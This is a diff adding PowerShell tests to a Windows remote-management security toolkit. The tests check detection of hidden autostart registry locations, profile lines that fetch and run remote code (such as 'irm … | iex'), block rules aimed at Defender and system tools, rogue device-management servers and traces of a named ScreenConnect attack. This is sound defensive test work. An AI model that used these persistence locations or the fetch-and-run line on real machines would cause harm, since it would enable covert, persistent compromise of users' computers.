@@ -635,4 +635,83 @@ Remove-Item Function:\Get-MpComputerStatus, Function:\Get-MpPreference
 # 37. The window on .NET 4.7.2: this attribute on a TextBox stops the whole layout from loading there; in a style it is fine
 foreach ($f in (Get-ChildItem (Join-Path $root 'ui') -Filter *.xaml)) { Assert-Equal ([regex]::Matches((Get-Content -Raw $f.FullName), '<TextBox[^>]* IsReadOnly=').Count) 0 "layout loads on .NET 4.7.2: $($f.Name)" }
 
+# 38. Hidden places from which Windows starts something, from a pretend registry
+Import-Module (Join-Path $root 'lib\RMMToolkit.Hidden.psm1') -Force -DisableNameChecking
+$reg = @{}; $read = { param($h, $p) $reg["$h\$p"] }
+$keys = { param($h, $p) $reg.Keys | Where-Object { $_ -like "$h\$p\*" } | ForEach-Object { $_.Substring("$h\$p\".Length) -replace '\\.*$', '' } | Select-Object -Unique }
+$sid = 'S-1-5-21-1-2-3-1001'; $nt = 'SOFTWARE\Microsoft\Windows NT\CurrentVersion'; $ctl = 'SYSTEM\CurrentControlSet\Control'
+# What a clean Windows has there
+$reg["HKLM\$nt\Windows"] = @{ AppInit_DLLs = ''; LoadAppInit_DLLs = 0 }; $reg["HKU\$sid\$nt\Windows"] = @{ Device = 'Printer' }
+$reg["HKLM\$ctl\SafeBoot"] = @{ AlternateShell = 'cmd.exe' }; $reg["HKLM\$ctl\Terminal Server\Wds\rdpwd"] = @{ StartupPrograms = 'rdpclip' }
+$reg['HKLM\SYSTEM\CurrentControlSet\Services\WinSock2\Parameters'] = @{ AutodialDLL = 'C:\Windows\System32\rasadhlp.dll' }
+$reg["HKLM\$ctl\Session Manager"] = @{ BootExecute = @('autocheck autochk *'); SetupExecute = @() }
+$reg["HKLM\$ctl\Lsa"] = @{ 'Notification Packages' = @('scecli'); 'Security Packages' = @('""') }
+$reg["HKU\$sid\Control Panel\Desktop"] = @{ 'SCRNSAVE.EXE' = '(None)' }
+Assert-Equal @(Get-StartPlaceEntries -Sids $sid -Read $read -Keys $keys).Count 0 'hidden start: nothing on a clean Windows'
+$reg["HKU\$sid\Environment"] = @{ UserInitMprLogonScript = 'C:\Users\Public\a.cmd'; Path = 'x' }
+$reg["HKLM\$ctl\Terminal Server\Wds\rdpwd"] = @{ StartupPrograms = 'rdpclip,evil' }
+$reg["HKLM\$ctl\Session Manager"] = @{ BootExecute = @('autocheck autochk *', 'bad') }
+$reg["HKLM\$nt\SilentProcessExit\notepad.exe"] = @{ MonitorProcess = 'C:\x\m.exe'; ReportingMode = 1 }
+$reg['HKLM\SOFTWARE\WOW6432Node\Microsoft\Command Processor'] = @{ AutoRun = 'C:\x\c.cmd' }
+$reg['HKLM\SOFTWARE\Microsoft\Office test\Special\Perf'] = @{ '' = 'C:\x\o.dll' }
+$e = @(Get-StartPlaceEntries -Sids $sid -Read $read -Keys $keys)
+Assert-Equal (($e | ForEach-Object { $_.Command } | Sort-Object) -join ' ') 'bad C:\Users\Public\a.cmd C:\x\c.cmd C:\x\m.exe C:\x\o.dll evil' 'hidden start: finds each, and only the odd part of a list'
+$fix = { param($cmd) New-HiddenStartFix ($e | Where-Object { $_.Command -eq $cmd }) }
+Assert-Equal "$((& $fix 'evil').Data.Changes[0].To) $((& $fix 'evil').Data.Changes[0].Type) $([bool](& $fix 'bad'))" 'rdpclip String False' 'hidden start: Windows'' own value comes back; what Windows needs to boot is only reported'
+$f = & $fix 'C:\Users\Public\a.cmd'
+Assert-Equal "$($f.Kind) $($f.Data.Changes[0].Path) $($null -eq $f.Data.Changes[0].To) $($f.On)" "Registry $sid\Environment True False" 'hidden start: sign-in script is removed, not ticked by itself'
+$now = Get-Date; $facts = { param($status, $days) [pscustomobject]@{ Created = $now.AddDays(-$days); Status = $status; Signer = 'CN=Example Inc.' } }
+$rate = { param($rare, $odd, $facts, $path) $r = Get-StartRating -Rare $rare -Suspicious $odd -Facts $facts -Path $path -Since $now.AddDays(-30); "$($r.Severity)|$($r.Why)" }
+Assert-Equal (& $rate $false $false (& $facts 'Valid' 2) 'C:\Program Files\X\x.exe') '|' 'hidden start: a new signed program in an everyday place is normal'
+Assert-Equal (& $rate $true $false (& $facts 'Valid' 400) 'C:\Program Files\X\x.exe') 'Low|hardly any program uses this place; signed by Example Inc.' 'hidden start: signed, but in a place nobody uses'
+Assert-Equal (& $rate $false $false (& $facts 'NotSigned' 2) 'C:\Windows\System32\x.dll') 'Medium|added recently and not signed' 'hidden start: new and unsigned'
+Assert-Equal (& $rate $true $false $null 'C:\x\gone.exe') 'Low|its program is not there' 'hidden start: program gone'
+Assert-Equal (& $rate $true $false $null 'if') 'Low|hardly any program uses this place' 'hidden start: a command without a path is not called missing'
+Assert-Equal (& $rate $false $true $null '') 'High|runs a suspicious command' 'hidden start: suspicious command'
+$dir = Join-Path ([IO.Path]::GetTempPath()) "rmmtk-profile-$PID"; New-Item -ItemType Directory $dir -Force | Out-Null; $f = Join-Path $dir 'profile.ps1'
+$code = { param([string[]]$Lines) [IO.File]::WriteAllLines($f, $Lines); Get-ProfileCommand -File $f -Patterns @($w.typedRunPatterns) }
+Assert-Equal (& $code 'Set-Alias ll ls', 'oh-my-posh init pwsh | Invoke-Expression', '(& conda shell.powershell hook) | Out-String | Invoke-Expression', '# irm https://x.test | iex', 'function ip { Invoke-RestMethod https://ip.example.test }') '' 'profile: what developers have there is fine'
+Assert-Equal (& $code 'Set-Alias ll ls', '  irm https://x.example.test/a | iex') 'irm https://x.example.test/a | iex' 'profile: fetches and runs'
+Remove-Item $dir -Recurse -Force
+
+$pol = 'SOFTWARE\Policies\Microsoft\Windows'; $reg = @{}
+Assert-Equal @(Get-BlockRuleFindings -Read $read -Keys $keys).Count 0 'block rules: none'
+$reg["HKLM\$pol\Safer\CodeIdentifiers\0\Paths\{1}"] = @{ ItemData = '%AppData%\*.exe' }; $reg["HKLM\$pol\Safer\CodeIdentifiers\0\Paths\{2}"] = @{ ItemData = '*.scr' }; $reg["HKLM\$pol\Safer\CodeIdentifiers\0\Paths\{3}"] = @{ ItemData = 'C:\Tools\mynet.exe' }
+Assert-Equal @(Get-BlockRuleFindings -Read $read -Keys $keys).Count 0 'block rules: those of a protection program are fine'
+$reg["HKLM\$pol\Safer\CodeIdentifiers\0\Paths\{4}"] = @{ ItemData = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe' }; $reg["HKLM\$pol\Safer\CodeIdentifiers\0\Paths\{5}"] = @{ ItemData = 'taskmgr.exe' }
+$reg["HKLM\$pol\SrpV2\Exe\{6}"] = @{ Value = '<FilePathRule Action="Deny"><Conditions><FilePathCondition Path="%PROGRAMFILES%\Windows Defender\*"/></Conditions></FilePathRule>' }
+$f = @(Get-BlockRuleFindings -Read $read -Keys $keys)
+Assert-Equal "$($f.Count) $($f[0].Severity) $($f[0].Fix.Data.Changes.Count) $($f[0].Fix.On) $($f[0].Title -match 'powershell\.exe' -and $f[0].Title -match 'taskmgr' -and $f[0].Title -match 'Defender' -and $f[0].Title -notmatch 'mynet|AppData')" '1 Medium 2 False True' 'block rules: Windows'' own tools and the antivirus'
+$f = @(Get-BlockRuleFindings -Read $read -Keys $keys -Managed $true); Assert-Equal "$($f[0].Severity) $([bool]$f[0].Fix)" 'Info False' 'block rules: a company may do that'
+
+# 39. Device management
+$x = { param($server, $new, $joined, $trusted) $r = Get-ManagementRating -Server $server -New $new -Joined $joined -Trusted $trusted; "$($r.Severity) $($r.Company)" }
+Assert-Equal (& $x 'abc-api.example.test' $true $false $false) 'High False' 'management: a server nobody knows, on a home PC'
+Assert-Equal (& $x 'enrollment.manage.microsoft.com' $false $false $false) 'Low True' 'management: a school or company for a long time'
+Assert-Equal (& $x 'enrollment.manage.microsoft.com' $true $false $false) 'Medium False' 'management: joined this month, so ask'
+Assert-Equal (& $x 'abc-api.example.test' $false $false $false) 'Medium False' 'management: there for a long time, may be the employer'
+Assert-Equal (& $x 'manage.microsoft.com.evil.example' $true $false $false) 'High False' 'management: a lookalike address'
+Assert-Equal (& $x 'enrollment.manage.microsoft.com' $false $true $false) 'Info True' 'management: a company''s own PC'
+Assert-Equal (& $x 'abc.example.test' $true $true $false) 'Medium False' 'management: a new unknown server on a company PC'
+Assert-Equal (& $x 'mdm.mymsp.example' $true $false $true) 'Info True' 'management: on the own trusted list'
+$reg = @{}; $root2 = 'SOFTWARE\Microsoft\Enrollments'
+$reg["HKLM\$root2\A"] = @{ ProviderID = 'WMI_Bridge_Server'; EnrollmentType = 20 }; $reg["HKLM\$root2\Context"] = @{ x = 1 }; $reg["HKLM\$root2\Status"] = @{}
+$m = @(Get-ManagementEnrollments -Read $read -Keys $keys -Time { $now })
+Assert-Equal $m.Count 0 'management: Windows'' own entries are no server'
+$reg["HKLM\$root2\B"] = @{ ProviderID = 'Example'; UPN = 'pat@example.test'; DiscoveryServiceFullURL = 'https://Abc-Api.example.test:443/EnrollmentServer/Discovery.svc' }; $reg["HKLM\$root2\C"] = @{ ProviderID = 'MS DM Server'; UPN = 'kim@school.example' }
+$m = @(Get-ManagementEnrollments -Read $read -Keys $keys -Time { $now } | Sort-Object Id)
+Assert-Equal "$($m[0].Server) $($m[0].Account) $($m[1].Server)" 'abc-api.example.test pat@example.test manage.microsoft.com' 'management: reads server and account'
+$m = @(Get-ManagementState -Watchlist $w -Enrollments $m -Joined $false)
+Assert-Equal (($m | ForEach-Object { "$($_.Severity) $($_.Company)" }) -join ', ') 'High False, Medium False' 'management: rated one by one'
+
+# 40. Attacks with a name
+Assert-Equal ((@('26.6.4.9700', '26.6.5.9742', '26.10.1.1', '9.0', '', 'unknown', '25.4.1 (x)') | ForEach-Object { Test-OldVersion $_ $w.safeVersions.screenconnect }) -join ' ') 'True False False True False False True' 'own client: older than the safe version'
+$worm = @($w.knownAttacks)[0]
+Assert-Equal "$($worm.name -match 'SCKit') $((Get-KnownClient $w '2588EF5C15954B10') -eq $worm.name) $(Get-KnownClient $w '0123456789abcdef')" 'True True ' 'known attack: by client ID'
+$clean = @(Get-KnownAttackTraces -Watchlist $w -Tasks ([pscustomobject]@{ TaskName = 'TrapWatcher'; TaskPath = '\' }) -RunKeys ([pscustomobject]@{ Name = 'OneDrive' }) -Processes ([pscustomobject]@{ Name = 'relay.exe'; ProcessId = 1 }) -Connections ([pscustomobject]@{ RemoteAddress = '185.99.255.128' }) -Instances ([pscustomobject]@{ ClientId = '0123456789abcdef'; CallbackHost = 'relay.example.test'; ImagePath = 'x?e=Access&c=Office' }) -Events ([pscustomobject]@{ Source = 'Service added'; Time = $now; Message = 'ScreenConnect Client (0123456789abcdef)' }) -Exists { $false })
+Assert-Equal $clean.Count 0 'known attack: nothing on a normal PC'
+$t = @(Get-KnownAttackTraces -Watchlist $w -Tasks ([pscustomobject]@{ TaskName = 'TrapWatch'; TaskPath = '\' }) -RunKeys ([pscustomobject]@{ Name = 'RelayTrapLiteAlert' }) -Processes ([pscustomobject]@{ Name = 'RelayTrap.exe'; ProcessId = 7 }) -Connections (1..3 | ForEach-Object { [pscustomobject]@{ RemoteAddress = '185.99.255.28' } }) `
+    -Instances ([pscustomobject]@{ ClientId = '0123456789abcdef'; CallbackHost = 'relay.example.test'; ImagePath = '"C:\x.exe" "?e=Access&h=relay.example.test&c=Exploited4"' }) -Events ([pscustomobject]@{ Source = 'Service added'; Time = $now; Message = 'Windows Update Agent (de362a425905bcc4) -> x' }) -Exists { param($p) $p -like '*\RelayTrap' })
+Assert-Equal (($t | ForEach-Object { $_.Kind }) -join ' ') 'Task Run Folder Process Client Connection Event' 'known attack: every kind of trace, each once'
+
 if ($fail) { Write-Host "`n$fail test(s) failed" -ForegroundColor Red; exit 1 } else { Write-Host "`nAll tests passed" -ForegroundColor Green }
